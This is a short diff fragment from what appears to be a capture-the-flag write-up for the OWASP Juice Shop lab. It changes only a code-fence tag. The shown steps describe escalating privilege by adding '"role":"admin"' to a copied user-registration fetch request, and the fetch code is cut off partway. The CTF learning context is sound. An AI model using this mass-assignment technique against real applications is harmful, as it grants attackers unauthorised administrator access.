@@ -8,7 +8,7 @@
 5. Copy the request as fetch command
 6. Modify the request body to include `"role":"admin"` and email/password parameters:
     - 
-    ```
+    ```javascript
     fetch("https://ctf.juice.cyber.epitest.eu/api/Users/", { "headers": {
     "accept": "application/json, text/plain, */*",
     "accept-language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
